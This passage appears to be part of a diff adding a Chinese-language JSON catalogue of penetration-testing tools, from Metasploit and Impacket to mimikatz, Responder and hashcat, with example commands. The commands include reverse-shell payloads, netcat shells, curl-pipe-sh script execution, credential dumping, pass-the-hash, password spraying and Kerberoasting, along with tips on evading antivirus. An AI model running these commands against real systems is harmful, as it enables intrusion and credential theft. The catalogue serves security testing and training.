+      "interfacing": "注册免费的 WPScan API Token，即可获取检出插件与主题版本对应的 CVE 漏洞数据。常用枚举参数：ap/at（全部插件/主题）、u（用户）、vp（存在漏洞的插件）。建议先配合 whatweb 确认目标运行的是 WordPress。",
+      "docs": [
+        {
+          "name": "WPScan 官方文档",
+          "url": "https://github.com/wpscanteam/wpscan#usage"
+        }
+      ]
+    },
+    {
+      "id": "metasploit",
+      "name": "Metasploit Framework",
+      "url": "https://github.com/rapid7/metasploit-framework",
+      "icon": "si:metasploit",
+      "category": "exploitation",
+      "summary": "业内最主流的漏洞利用框架，内置庞大模块库（漏洞利用、辅助探测与后渗透模块），支持通过 msfvenom 生成载荷、统一管理会话与监听器，并提供脚本化与自动化能力。",
+      "install": "Arch：`sudo pacman -S metasploit`。Kali / Debian：`sudo apt install metasploit-framework`。",
+      "basics": [
+        {
+          "title": "初始化数据库",
+          "command": "sudo msfdb init",
+          "note": "启用工作区、主机与服务资产追踪，并大幅加快模块检索速度。"
+        },
+        {
+          "title": "启动控制台",
+          "command": "msfconsole -q"
+        },
+        {
+          "title": "检索并选用模块",
+          "command": "search type:exploit platform:windows smb"
+        },
+        {
+          "title": "配置参数并执行",
+          "command": "use exploit/...; set RHOSTS <ip>; set LHOST <ip>; run"
+        },
+        {
+          "title": "启动 multi/handler 接收载荷回连",
+          "command": "use exploit/multi/handler; set payload windows/x64/meterpreter/reverse_tcp; run"
+        },
+        {
+          "title": "生成 Windows 载荷",
+          "command": "msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=<ip> LPORT=4444 -f exe -o shell.exe"
+        },
+        {
+          "title": "生成 Linux ELF 载荷",
+          "command": "msfvenom -p linux/x64/shell_reverse_tcp LHOST=<ip> LPORT=4444 -f elf -o shell.elf"
+        },
+        {
+          "title": "通过资源脚本自动化执行",
+          "command": "msfconsole -q -r setup.rc"
+        }
+      ],
+      "interfacing": "msfdb 提供 PostgreSQL 数据库后端与工作区管理，可通过 `db_import` 直接导入 Nmap XML 扫描结果。支持使用 .rc 资源脚本实现自动化，或借助 pymetasploit3 Python 库通过 RPC（`msfrpcd`）以编程方式驱动。普通会话可通过 `sessions -u` 升级为 Meterpreter，随后直接针对活跃会话运行后渗透（post）模块。",
+      "docs": [
+        {
+          "name": "Metasploit 官方文档",
+          "url": "https://docs.metasploit.com/"
+        },
+        {
+          "name": "msfvenom 使用指南",
+          "url": "https://docs.metasploit.com/docs/using-metasploit/basics/how-to-use-msfvenom.html"
+        }
+      ]
+    },
+    {
+      "id": "searchsploit",
+      "name": "searchsploit (Exploit-DB)",
+      "url": "https://gitlab.com/exploit-database/exploitdb",
+      "icon": "lucide:search",
+      "category": "exploitation",
+      "summary": "Exploit-DB 本地命令行检索工具，支持在离线环境下查找、查阅并复制公开的漏洞利用代码（EXP）。",
+      "install": "Arch：`sudo pacman -S exploitdb`。Kali / Debian：`sudo apt install exploitdb`。",
+      "basics": [
+        {
+          "title": "检索漏洞利用代码",
+          "command": "searchsploit apache 2.4"
+        },
+        {
+          "title": "将利用代码复制到当前目录",
+          "command": "searchsploit -m <path/id>"
+        },
+        {
+          "title": "查看利用代码路径并审阅内容",
+          "command": "searchsploit -x <path/id>"
+        },
+        {
+          "title": "更新本地漏洞库",
+          "command": "searchsploit -u"
+        },
+        {
+          "title": "基于 Nmap XML 结果批量检索",
+          "command": "searchsploit --nmap scan.xml"
+        }
+      ],
+      "interfacing": "使用 --nmap 传入 Nmap XML 输出即可自动匹配识别到的服务漏洞；-m 会将利用代码复制到当前目录以便修改。运行任何公开 EXP 前务必通读源码，并按需调整偏移量、IP 与载荷。",
+      "docs": [
+        {
+          "name": "searchsploit 使用手册",
+          "url": "https://www.exploit-db.com/searchsploit"
+        }
+      ]
+    },
+    {
+      "id": "netcat-socat",
+      "name": "netcat / socat / pwncat-cs",
+      "url": "http://www.dest-unreach.org/socat/",
+      "icon": "lucide:cable",
+      "category": "exploitation",
+      "summary": "核心 TCP/UDP 通信管道三件套：netcat 用于快速监听与反弹 Shell，socat 擅长构建稳定、可加密的双向数据中继，pwncat-cs 则是自带增强特性的后渗透 Shell 监听器。",
+      "install": "Arch：`sudo pacman -S openbsd-netcat socat` 与 `pipx install pwncat-cs`。Kali / Debian：`sudo apt install netcat-traditional socat` 与 `pipx install pwncat-cs`。",
+      "basics": [
+        {
+          "title": "启动监听（接收反弹 Shell）",
+          "command": "nc -lvnp 4444"
+        },
+        {
+          "title": "主动外连（正向/反弹 Shell）",
+          "command": "nc <ip> 4444 -e /bin/bash",
+          "note": "仅部分 nc 版本支持 -e 参数，不支持时请改用 mkfifo 管道方案。"
+        },
+        {
+          "title": "稳定交互式 Shell（两端均使用 socat）",
+          "command": "socat file:`tty`,raw,echo=0 tcp-listen:4444"
+        },
+        {
+          "title": "socat 加密监听",
+          "command": "socat OPENSSL-LISTEN:4444,cert=server.pem,verify=0 -"
+        },
+        {
+          "title": "pwncat-cs 自动升级 PTY 监听",
+          "command": "pwncat-cs -lp 4444"
+        },
+        {
+          "title": "使用 nc 传输文件",
+          "command": "nc -lvnp 9001 > loot.tar  # sender: nc <ip> 9001 < loot.tar"
+        }
+      ],
+      "interfacing": "相较于易断连的 nc，socat 能提供完整交互且支持 TLS 加密的隧道。pwncat-cs 可自动稳定 Shell，并内置本地/远程文件管理、权限维持与提权辅助模块。用 nc 接到普通 Shell 后的经典 PTY 升级手法：执行 `python3 -c 'import pty;pty.spawn(\"/bin/bash\")'`，随后挂起到后台并运行 `stty raw -echo; fg`。",
+      "docs": [
+        {
+          "name": "socat 手册页",
+          "url": "http://www.dest-unreach.org/socat/doc/socat.html"
+        },
+        {
+          "name": "pwncat-cs 官方文档",
+          "url": "https://pwncat.readthedocs.io/"
+        }
+      ]
+    },
+    {
+      "id": "chisel",
+      "name": "Chisel",
+      "url": "https://github.com/jpillora/chisel",
+      "icon": "lucide:waypoints",
+      "category": "post-exploitation",
+      "summary": "基于 HTTP 传输并由 SSH 加密的高速 TCP/UDP 隧道工具，用于在目标主机缺乏原生隧道能力时实施内网穿透与端口转发。",
+      "install": "Arch：`yay -S chisel`（AUR）；或使用 `go install github.com/jpillora/chisel@latest`。单文件静态编译二进制，便于直接投递至目标主机。",
+      "basics": [
+        {
+          "title": "启动服务端（攻击机，允许反向转发与 SOCKS）",
+          "command": "chisel server -p 8080 --reverse"
+        },
+        {
+          "title": "客户端建立反向 SOCKS 代理",
+          "command": "chisel client <attacker>:8080 R:socks",
+          "note": "在攻击机 127.0.0.1:1080 开启经由目标主机转发的 SOCKS5 代理。"
+        },
+        {
+          "title": "反向端口转发远程内网服务",
+          "command": "chisel client <attacker>:8080 R:3389:10.0.0.5:3389"
+        },
+        {
+          "title": "本地端口转发",
+          "command": "chisel client <attacker>:8080 1433:10.0.0.9:1433"
+        }
+      ],
+      "interfacing": "将反向 SOCKS 代理与 proxychains 配合使用，即可让常规工具经由跳板机访问内网。务必保持客户端与服务端版本一致，以免出现协议不兼容；单文件静态二进制可轻松部署至 Linux / Windows 目标。",
+      "docs": [
+        {
+          "name": "Chisel 项目说明",
+          "url": "https://github.com/jpillora/chisel"
+        }
+      ]
+    },
+    {
+      "id": "ligolo-ng",
+      "name": "Ligolo-ng",
+      "url": "https://github.com/nicocha30/ligolo-ng",
+      "icon": "lucide:route",
+      "category": "post-exploitation",
+      "summary": "新一代内网穿透与跳板转发工具，在攻击机侧创建虚拟 TUN 网卡，通过标准系统路由直通目标内网，无需依赖 proxychains。",
+      "install": "Arch：`yay -S ligolo-ng`（AUR）；或直接从 GitHub Releases 下载 proxy 与 agent 预编译二进制文件。",
+      "basics": [
+        {
+          "title": "启动 proxy 服务端（攻击机）",
+          "command": "./proxy -selfcert"
+        },
+        {
+          "title": "创建 TUN 虚拟网卡（在控制台中执行）",
+          "command": "interface_create --name ligolo"
+        },
+        {
+          "title": "在目标主机运行 agent",
+          "command": "./agent -connect <attacker>:11601 -ignore-cert"
+        },
+        {
+          "title": "选择回连会话",
+          "command": "session"
+        },
+        {
+          "title": "添加通往内网网段的路由",
+          "command": "interface_add_route --name ligolo --route 10.10.20.0/24"
+        },
+        {
+          "title": "启动隧道",
+          "command": "tunnel_start --tun ligolo"
+        }
+      ],
+      "interfacing": "添加路由并启动隧道后，本机所有工具均可通过 ligolo 网卡透明直连内网，告别 SOCKS 与 proxychains 封装。-ignore-cert 仅建议在实验环境使用，实战中请校验证书指纹；借助 listener 监听器功能还可将攻击机服务反向暴露给目标内网。",
+      "docs": [
+        {
+          "name": "Ligolo-ng 官方文档",
+          "url": "https://docs.ligolo.ng/"
+        }
+      ]
+    },
+    {
+      "id": "proxychains",
+      "name": "proxychains-ng",
+      "url": "https://github.com/rofl0r/proxychains-ng",
+      "icon": "lucide:waypoints",
+      "category": "post-exploitation",
+      "summary": "强制将任意程序的 TCP 连接导向 SOCKS / HTTP 代理链，使原生不支持代理的工具也能经由跳板机访问目标内网。",
+      "install": "Arch：`sudo pacman -S proxychains-ng`。Kali / Debian：`sudo apt install proxychains4`。",
+      "basics": [
+        {
+          "title": "编辑代理链配置",
+          "command": "sudoedit /etc/proxychains.conf  # add: socks5 127.0.0.1 1080"
+        },
+        {
+          "title": "通过代理链运行工具",
+          "command": "proxychains4 nmap -sT -Pn -p 445 10.10.20.5"
+        },
+        {
+          "title": "通过代理链连接 RDP 或其他客户端",
+          "command": "proxychains4 xfreerdp /v:10.10.20.5"
+        },
+        {
+          "title": "静默模式运行",
+          "command": "proxychains4 -q curl http://10.10.20.5"
+        }
+      ],
+      "interfacing": "常配合 Chisel、Ligolo 或 ssh -D 建立的 SOCKS 代理使用。经代理扫描时需采用 TCP 全连接扫描（-sT）并附加 -Pn，因为 SYN 扫描与 ICMP 无法穿越 SOCKS。proxy_dns 及 strict_chain / dynamic_chain 策略均在配置文件中调整。",
+      "docs": [
+        {
+          "name": "proxychains-ng 项目说明",
+          "url": "https://github.com/rofl0r/proxychains-ng"
+        }
+      ]
+    },
+    {
+      "id": "impacket",
+      "name": "Impacket",
+      "url": "https://github.com/fortra/impacket",
+      "icon": "lucide:network",
+      "category": "active-directory",
+      "summary": "涵盖底层网络协议实现的 Python 安全工具集，内置面向 SMB / MSRPC / Kerberos 的开箱即用脚本，覆盖针对 Windows 与 Active Directory 的远程命令执行、凭据转储、认证中继与票据攻击。",
+      "install": "Arch：`sudo pacman -S impacket`；其他系统可使用 `pipx install impacket`。在 Kali 中各脚本默认带有 `impacket-` 前缀。",
+      "basics": [
+        {
+          "title": "远程命令执行（SMB）",
+          "command": "impacket-psexec '<domain>/<user>:<pass>@<ip>'"
+        },
+        {
+          "title": "更隐蔽的 WMI 远程执行",
+          "command": "impacket-wmiexec '<domain>/<user>:<pass>@<ip>'"
+        },
+        {
+          "title": "远程转储系统凭据",
+          "command": "impacket-secretsdump '<domain>/<user>:<pass>@<ip>'"
+        },
+        {
+          "title": "Kerberoasting（请求 SPN 服务票据）",
+          "command": "impacket-GetUserSPNs -request '<domain>/<user>:<pass>'"
+        },
+        {
+          "title": "AS-REP Roasting 攻击",
+          "command": "impacket-GetNPUsers '<domain>/' -usersfile users.txt -no-pass"
+        },
+        {
+          "title": "哈希传递（Pass-the-Hash）",
+          "command": "impacket-psexec -hashes :<NTLM> '<domain>/<user>@<ip>'"
+        },
+        {
+          "title": "启动 SMB 中继服务端",
+          "command": "impacket-ntlmrelayx -tf targets.txt -smb2support"
+        }
+      ],
+      "interfacing": "多数脚本统一采用 `domain/user:password@host` 目标格式，支持通过 -hashes 实施哈希传递，或结合 -k / -no-pass 与 KRB5CCNAME 票据缓存进行 Kerberos 认证。ntlmrelayx 常与 Responder 联用（需先在 Responder 中关闭 SMB / HTTP 服务）；获取的票据哈希可直接交由 Hashcat 爆破，secretsdump 转储的凭据则可用于横向复用。",
+      "docs": [
+        {
+          "name": "Impacket 示例脚本集",
+          "url": "https://github.com/fortra/impacket/tree/master/examples"
+        }
+      ]
+    },
+    {
+      "id": "netexec",
+      "name": "NetExec (nxc)",
+      "url": "https://github.com/Pennyw0rth/NetExec",
+      "icon": "lucide:network",
+      "category": "active-directory",
+      "summary": "CrackMapExec 的持续维护继任者，内网横向渗透瑞士军刀：支持对 SMB / WinRM / LDAP / MSSQL / RDP / SSH 进行批量扫描、凭据验证、信息枚举与后渗透模块执行，主命令为 `nxc`。",
+      "install": "Arch：`yay -S netexec`（AUR）；或使用 `pipx install netexec`。",
+      "basics": [
+        {
+          "title": "通过 SMB 批量验证凭据（密码喷洒）",
+          "command": "nxc smb 10.10.10.0/24 -u user -p 'Password1'"
+        },
+        {
+          "title": "哈希传递验证",
+          "command": "nxc smb <ip> -u Administrator -H <NTLM>"
+        },
+        {
+          "title": "枚举共享目录",
+          "command": "nxc smb <ip> -u user -p pass --shares"
+        },
+        {
+          "title": "转储 SAM 与 LSA 凭据",
+          "command": "nxc smb <ip> -u Administrator -p pass --sam --lsa"
+        },
+        {
+          "title": "LDAP：Kerberoasting / AS-REP Roasting",
+          "command": "nxc ldap <ip> -u user -p pass --kerberoasting out.txt"
+        },
+        {
+          "title": "通过 WinRM 远程执行命令",
+          "command": "nxc winrm <ip> -u user -p pass -x 'whoami'"
+        },
+        {
+          "title": "获取域密码策略",
+          "command": "nxc smb <ip> -u user -p pass --pass-pol"
+        }
+      ],
+      "interfacing": "扫描结果按协议分库本地存储（详见 `nxc smb --help`），输出中出现 Pwn3d! 标识即代表具备管理员权限；可通过 `-M` 加载扩展模块（如 -M spider_plus）。获取的哈希可交由 Hashcat 爆破，已验证的有效凭据可反哺给 BloodHound 与 Impacket。用于全面替代已弃用的 `crackmapexec` / `cme`。",
+      "docs": [
+        {
+          "name": "NetExec 官方 Wiki",
+          "url": "https://www.netexec.wiki/"
+        }
+      ]
+    },
+    {
+      "id": "bloodhound",
+      "name": "BloodHound CE",
+      "url": "https://github.com/SpecterOps/BloodHound",
+      "icon": "lucide:workflow",
+      "category": "active-directory",
+      "summary": "以图谱方式可视化分析 Active Directory（及 Azure）内部权限关系，快速揭示通往高价值目标的攻击路径。BloodHound CE 为当前主流社区版，数据可通过 SharpHound（Windows 端）或 bloodhound-ce-python（远程采集）收集。",
+      "install": "服务端（CE）：通过官方 docker-compose 部署运行。采集器：`pipx install bloodhound-ce` 可安装 `bloodhound-ce-python`，SharpHound 需另行下载。（旧版 BloodHound 4.x 则对应 `bloodhound-python`。）",
+      "basics": [
+        {
+          "title": "启动 CE 服务端（Docker）",
+          "command": "curl -L https://ghst.ly/getbhce | docker compose -f - up"
+        },
+        {
+          "title": "远程采集域内数据（CE 采集器）",
+          "command": "bloodhound-ce-python -u <user> -p <pass> -d <domain> -ns <dc-ip> -c All"
+        },
+        {
+          "title": "在域内主机本地采集（SharpHound）",
+          "command": "SharpHound.exe -c All"
+        },
+        {
+          "title": "导入采集数据",
+          "command": "# upload the resulting .zip in the BloodHound CE web UI"
+        },
+        {
+          "title": "分析攻击路径",
+          "command": "# use built-in queries: Shortest Paths to Domain Admins, Kerberoastable users, etc."
+        }
+      ],
+      "interfacing": "CE 版为基于 PostgreSQL + Neo4j 的 Web 应用，直接上传采集器生成的 .zip 压缩包即可；旧版桌面 GUI 则是将 JSON 导入 Neo4j。利用内置或自定义 Cypher 查询定位提权与横向路径后，再配合 NetExec、Impacket、Certipy 或 Rubeus 落地实施。注意采集器需与服务端版本对应：CE 版使用 bloodhound-ce-python，bloodhound-python 仅适用于旧版 4.2 / 4.3。",
+      "docs": [
+        {
+          "name": "BloodHound CE 官方文档",
+          "url": "https://bloodhound.specterops.io/"
+        }
+      ]
+    },
+    {
+      "id": "certipy",
+      "name": "Certipy",
+      "url": "https://github.com/ly4k/Certipy",
+      "icon": "lucide:key-round",
+      "category": "active-directory",
+      "summary": "用于枚举并利用 Active Directory 证书服务（AD CS）错误配置（涵盖 ESC1–ESC16 攻击手法），通过伪造或申请高权限证书实现域内提权直至拿下域控。",
+      "install": "`pipx install certipy-ad`（官方持续维护的包名，安装后调用命令为 `certipy`）。",
+      "basics": [
+        {
+          "title": "排查存在漏洞的证书模板",
+          "command": "certipy find -u user@domain -p pass -dc-ip <dc> -vulnerable -stdout"
+        },
+        {
+          "title": "申请伪造证书（ESC1 利用）",
+          "command": "certipy req -u user@domain -p pass -ca <CA> -template <tpl> -upn administrator@domain"
+        },
+        {
+          "title": "使用证书认证（换取 TGT 与 NT 哈希）",
+          "command": "certipy auth -pfx administrator.pfx -dc-ip <dc>"
+        },
+        {
+          "title": "影子凭据攻击（Shadow Credentials）",
+          "command": "certipy shadow auto -u user@domain -p pass -account <target>"
+        }
+      ],
+      "interfacing": "`find -vulnerable` 会自动标注具体的 ESC 漏洞类型；按 req 接 auth 的顺序即可将证书换取为 TGT 票据或 NT 哈希，再交由 Impacket / NetExec 接管权限。支持 Kerberos（-k）与哈希传递认证，可与 BloodHound 中的 AD CS 关系边无缝配合。",
+      "docs": [
+        {
+          "name": "Certipy 官方 Wiki",
+          "url": "https://github.com/ly4k/Certipy/wiki"
+        }
+      ]
+    },
+    {
+      "id": "rubeus",
+      "name": "Rubeus",
+      "url": "https://github.com/GhostPack/Rubeus",
+      "icon": "lucide:key",
+      "category": "active-directory",
+      "summary": "基于 Windows / .NET 的底层 Kerberos 攻击工具集，覆盖票据申请、Kerberoasting、AS-REP Roasting、哈希重写（Overpass-the-Hash）、票据传递（Pass-the-Ticket）及委派攻击，运行于域内主机或已控落脚点。",
+      "install": "无系统软件源包——需通过 Visual Studio 从源码编译，或获取预编译的 Rubeus.exe（如 SharpCollection）。直接在 Windows 目标主机上运行。",
+      "basics": [
+        {
+          "title": "Kerberoasting 攻击",
+          "command": "Rubeus.exe kerberoast /outfile:hashes.txt"
+        },
+        {
+          "title": "AS-REP Roasting 攻击",
+          "command": "Rubeus.exe asreproast /format:hashcat"
+        },
+        {
+          "title": "申请 TGT 票据（asktgt）",
+          "command": "Rubeus.exe asktgt /user:<u> /rc4:<ntlm> /ptt"
+        },
+        {
+          "title": "哈希重写并注入票据（Overpass-the-Hash）",
+          "command": "Rubeus.exe asktgt /user:<u> /aes256:<key> /ptt"
+        },
+        {
+          "title": "实时监听并捕获域内票据",
+          "command": "Rubeus.exe monitor /interval:5"
+        }
+      ],
+      "interfacing": "/ptt 可将票据直接注入当前登录会话立即生效；/outfile 配合 /format:hashcat 可输出适配 Hashcat 的爆破格式。常与 mimikatz 配合处理票据，或与 Linux 侧的 Impacket 协同作战；实战中通常由 C2 反射加载至内存执行以避免落地。",
+      "docs": [
+        {
+          "name": "Rubeus 项目说明",
+          "url": "https://github.com/GhostPack/Rubeus"
+        }
+      ]
+    },
+    {
+      "id": "mimikatz",
+      "name": "mimikatz",
+      "url": "https://github.com/gentilkiwi/mimikatz",
+      "icon": "lucide:key",
+      "category": "active-directory",
+      "summary": "Windows 平台最经典的凭据提取利器：可从内存中转储明文密码、哈希与 Kerberos 票据，并支持哈希传递、票据传递及 DCSync 攻击。",
+      "install": "无系统软件源包——从 GitHub 仓库下载已签名的发行版，在 Windows 目标机上运行 mimikatz.exe（多数核心模块需要管理员或 SYSTEM 权限）。",
+      "basics": [
+        {
+          "title": "开启调试权限",
+          "command": "privilege::debug"
+        },
+        {
+          "title": "转储登录密码与哈希",
+          "command": "sekurlsa::logonpasswords"
+        },
+        {
+          "title": "哈希传递（Pass-the-Hash）",
+          "command": "sekurlsa::pth /user:Administrator /domain:<d> /ntlm:<hash> /run:cmd.exe"
+        },
+        {
+          "title": "通过 DCSync 同步指定账户哈希",
+          "command": "lsadump::dcsync /user:<domain>\\\\krbtgt"
+        },
+        {
+          "title": "导出内存中的 Kerberos 票据",
+          "command": "sekurlsa::tickets /export"
+        }
+      ],
+      "interfacing": "依赖 SeDebugPrivilege 或 SYSTEM 权限，操作前需先执行 `privilege::debug`。DCSync 要求具备域目录复制权限（常通过 BloodHound 路径分析获取）；借助 `kerberos::golden` 伪造黄金票据/白银票据可实现长期权限维持。该工具特征已被各大 AV / EDR 严密查杀，实战中通常需要免杀处理或纯内存加载。",
+      "docs": [
+        {
+          "name": "mimikatz 官方 Wiki",
+          "url": "https://github.com/gentilkiwi/mimikatz/wiki"
+        }
+      ]
+    },
+    {
+      "id": "responder",
+      "name": "Responder",
+      "url": "https://github.com/lgandx/Responder",
+      "icon": "lucide:radio-tower",
+      "category": "active-directory",
+      "summary": "LLMNR / NBT-NS / mDNS 投毒与恶意认证服务工具，通过应答局域网广播名称解析请求捕获 NetNTLM 哈希，并可配合实施认证中继攻击。",
+      "install": "Arch：`yay -S responder`（AUR）。Kali / Debian：系统默认预装（命令为 `responder`）。",
+      "basics": [
+        {
+          "title": "在指定网卡开启投毒并捕获哈希",
+          "command": "sudo responder -I eth0"
+        },
+        {
+          "title": "仅监听分析模式（不主动投毒）",
+          "command": "sudo responder -I eth0 -A"
+        },
+        {
+          "title": "查看已捕获的哈希日志",
+          "command": "ls /usr/share/responder/logs/"
+        }
+      ],
+      "interfacing": "捕获的 NetNTLMv2 哈希可使用 Hashcat（模式 5600）离线爆破。若需改为中继利用而非离线破解，请在 Responder.conf 中关闭 SMB 与 HTTP 服务，并同步运行 impacket-ntlmrelayx。投毒前建议先用 -A 观察内网广播流量。",
+      "docs": [
+        {
+          "name": "Responder 官方 Wiki",
+          "url": "https://github.com/lgandx/Responder/wiki"
+        }
+      ]
+    },
+    {
+      "id": "evil-winrm",
+      "name": "Evil-WinRM",
+      "url": "https://github.com/Hackplayers/evil-winrm",
+      "icon": "lucide:terminal",
+      "category": "active-directory",
+      "summary": "Windows 后渗透场景下的标配 WinRM 交互终端：提供远程 PowerShell 会话，内置文件上传下载、脚本与 .NET 程序集纯内存加载，以及哈希传递认证支持。",
+      "install": "Arch：`yay -S evil-winrm`（AUR，Ruby gem）或 `gem install evil-winrm`。Kali / Debian：`sudo apt install evil-winrm`。",
+      "basics": [
+        {
+          "title": "使用账号密码连接",
+          "command": "evil-winrm -i <ip> -u Administrator -p 'Password1'"
+        },
+        {
+          "title": "哈希传递登录",
+          "command": "evil-winrm -i <ip> -u Administrator -H <NTLM>"
+        },
+        {
+          "title": "上传与下载文件",
+          "command": "upload local.exe   # and: download C:\\\\loot.txt"
+        },
+        {
+          "title": "在内存中加载 .NET 程序集",
+          "command": "Invoke-Binary /path/Rubeus.exe"
+        },
+        {
+          "title": "挂载本地脚本与可执行文件目录",
+          "command": "evil-winrm -i <ip> -u u -p p -s /scripts -e /exe"
+        }
+      ],
+      "interfacing": "要求目标开放 WinRM 端口（5985 / 5986）且当前账户位于 Remote Management Users 组。-s / -e 用于指定内置 `menu` 命令加载脚本与二进制的本地目录，Invoke-Binary 与 Bypass-4MSI 可辅助绕过防护并在内存运行工具；常接续 NetExec 验证有效的 WinRM 凭据或哈希使用。",
+      "docs": [
+        {
+          "name": "Evil-WinRM 项目说明",
+          "url": "https://github.com/Hackplayers/evil-winrm"
+        }
+      ]
+    },
+    {
+      "id": "kerbrute",
+      "name": "Kerbrute",
+      "url": "https://github.com/ropnop/kerbrute",
+      "icon": "lucide:key",
+      "category": "active-directory",
+      "summary": "一款高速 Kerberos 预认证工具，用于枚举有效的 AD 域用户名，并执行低频隐蔽的密码喷洒，相较 SMB 爆破可大幅减少登录失败日志事件。",
+      "install": "Arch：`yay -S kerbrute-bin`（AUR）；或直接从 GitHub Releases 下载预编译二进制文件。",
+      "basics": [
+        {
+          "title": "枚举有效用户",
+          "command": "kerbrute userenum -d <domain> --dc <dc-ip> users.txt"
+        },
+        {
+          "title": "密码喷洒",
+          "command": "kerbrute passwordspray -d <domain> --dc <dc-ip> users.txt 'Spring2026!'"
+        },
+        {
+          "title": "针对单个用户爆破",
+          "command": "kerbrute bruteuser -d <domain> --dc <dc-ip> passwords.txt <user>"
+        }
+      ],
+      "interfacing": "`userenum` 通过 Kerberos 错误码区分有效账号（不会触发登录事件）。可将确认存在的用户列表直接送入 `GetNPUsers`（AS-REP Roasting）或用于后续密码喷洒。务必遵守域内账号锁定策略——应针对大量用户喷洒单个密码，切忌对同一用户高频尝试多个密码。",
+      "docs": [
+        {
+          "name": "Kerbrute 官方说明文档（README）",
+          "url": "https://github.com/ropnop/kerbrute"
+        }
+      ]
+    },
+    {
+      "id": "peas",
+      "name": "LinPEAS / WinPEAS",
+      "url": "https://github.com/peass-ng/PEASS-ng",
+      "icon": "lucide:footprints",
+      "category": "post-exploitation",
+      "summary": "面向 Linux（LinPEAS）和 Windows（WinPEAS）的权限提升枚举脚本，可自动搜寻系统错误配置、敏感凭据及已知提权路径，并通过颜色高亮标注高概率突破口。",
+      "install": "无需通过包管理器安装——从 PEASS-ng Releases 页面下载，或直接在目标主机上拉取运行：`curl -L https://github.com/peass-ng/PEASS-ng/releases/latest/download/linpeas.sh | sh`。",
+      "basics": [
+        {
+          "title": "运行 LinPEAS",
+          "command": "./linpeas.sh | tee linpeas.out"
+        },
+        {
+          "title": "直接从内存无落地运行 LinPEAS",
+          "command": "curl -L .../linpeas.sh | sh"
+        },
+        {
+          "title": "运行 WinPEAS",
+          "command": "winPEASx64.exe"
+        },
+        {
+          "title": "仅聚焦扫描指定模块",
+          "command": "./linpeas.sh -o SysI,Devs"
+        }
+      ],
+      "interfacing": "红底黄字高亮标注最值得关注的发现（99% 级别几乎可确认为直接提权漏洞）。将检出的 SUID/sudo 项对照 GTFOBins 排查，Windows 发现则对照 LOLBAS 查询。建议用 `tee` 保存完整输出以便回溯复查；同时配合 `pspy` 运行，捕捉 PEAS 静态检查无法发现的定时任务与后台进程。",
+      "docs": [
+        {
+          "name": "PEASS-ng 官方仓库",
+          "url": "https://github.com/peass-ng/PEASS-ng"
+        }
+      ]
+    },
+    {
+      "id": "pspy",
+      "name": "pspy",
+      "url": "https://github.com/DominicBreuker/pspy",
+      "icon": "lucide:eye",
+      "category": "post-exploitation",
+      "summary": "无需 root 权限即可实时监控 Linux 进程与文件系统事件，可暴露其他用户执行的 cron 任务、定时作业及命令行，是挖掘本地提权线索的经典利器。",
+      "install": "Arch：`yay -S pspy` 或 `pspy-bin`（AUR）；也可直接从 GitHub 下载静态编译的 `pspy32`/`pspy64` 二进制文件并上传至目标机。",
+      "basics": [
+        {
+          "title": "运行（64 位）",
+          "command": "./pspy64"
+        },
+        {
+          "title": "详细模式并监控文件事件",
+          "command": "./pspy64 -pf -i 1000"
+        },
+        {
+          "title": "监控指定目录",
+          "command": "./pspy64 -r /etc -r /tmp"
+        }
+      ],
+      "interfacing": "挂起运行等待计划任务触发，即可捕获完整的执行命令行（常包含明文密码，或以 root 身份运行的可写脚本）。结合 LinPEAS 的枚举结果，可进一步确认是否存在可劫持的定时任务。本身为静态二进制文件，在目标主机上零依赖即可运行。",
+      "docs": [
+        {
+          "name": "pspy 官方说明文档（README）",
+          "url": "https://github.com/DominicBreuker/pspy"
+        }
+      ]
+    },
+    {
+      "id": "hashcat",
+      "name": "hashcat",
+      "url": "https://hashcat.net/hashcat/",
+      "icon": "si:hashcat",
+      "category": "password",
+      "summary": "业内领先的 GPU 加速密码破解工具，支持数百种哈希算法，涵盖字典攻击、规则攻击、掩码攻击及混合攻击模式。",
+      "install": "Arch：`sudo pacman -S hashcat`。Kali/Debian：`sudo apt install hashcat`。（需正确配置 GPU 驱动或 OpenCL 环境以发挥全速性能。）",
+      "basics": [
+        {
+          "title": "字典攻击",
+          "command": "hashcat -m 0 -a 0 hashes.txt rockyou.txt",
+          "note": "`-m 0` 代表 MD5；请根据目标哈希类型选择对应的模式编号。"
+        },
+        {
+          "title": "字典加规则攻击",
+          "command": "hashcat -m 1000 -a 0 ntlm.txt rockyou.txt -r rules/best64.rule"
+        },
+        {
+          "title": "掩码（暴力）攻击",
+          "command": "hashcat -m 0 -a 3 hashes.txt '?u?l?l?l?l?d?d'"
+        },
+        {
+          "title": "破解 NetNTLMv2（来自 Responder 捕获）",
+          "command": "hashcat -m 5600 ntlmv2.txt rockyou.txt"
+        },
+        {
+          "title": "破解 Kerberoasting 票据（TGS-REP）",
+          "command": "hashcat -m 13100 kerb.txt rockyou.txt"
+        },
+        {
+          "title": "查看已破解结果",
+          "command": "hashcat -m 1000 ntlm.txt --show"
+        },
+        {
+          "title": "对指定模式进行基准测速",
+          "command": "hashcat -b -m 1000"
+        }
+      ],
+      "interfacing": "破解前先使用 `hashid` 或 `name-that-hash` 识别哈希类型，再确定 `-m` 模式编号。Potfile 会自动缓存已破解记录，使用 `--show` 可直接回读结果。高频模式编号速记：`1000` NTLM、`5600` NetNTLMv2、`13100` Kerberoasting、`18200` AS-REP Roasting、`22000` WPA。可直接承接 Impacket、NetExec、Responder 导出或捕获的票据与哈希。",
+      "docs": [
+        {
+          "name": "hashcat 官方 Wiki",
+          "url": "https://hashcat.net/wiki/"
+        },
+        {
+          "name": "常见哈希示例与模式对照表",
+          "url": "https://hashcat.net/wiki/doku.php?id=example_hashes"
+        }
+      ]
+    },
+    {
+      "id": "john",
+      "name": "John the Ripper",
+      "url": "https://www.openwall.com/john/",
+      "icon": "lucide:key-round",
+      "category": "password",
+      "summary": "一款功能全面的 CPU 密码破解工具，其 Jumbo 版本内置数十个 `*2john` 辅助提取器，可将各类加密文件（ZIP、PDF、SSH 私钥、各类哈希等）转换为可破解的哈希格式。",
+      "install": "Arch：`sudo pacman -S john`（Jumbo 版）。Kali/Debian：`sudo apt install john`。",
+      "basics": [
+        {
+          "title": "自动识别格式并执行字典破解",
+          "command": "john --wordlist=rockyou.txt hashes.txt"
+        },
+        {
+          "title": "手动指定哈希格式",
+          "command": "john --format=nt --wordlist=rockyou.txt ntlm.txt"
+        },
+        {
+          "title": "查看已破解结果",
+          "command": "john --show hashes.txt"
+        },
+        {
+          "title": "从加密 ZIP 提取哈希",
+          "command": "zip2john secret.zip > zip.hash"
+        },
+        {
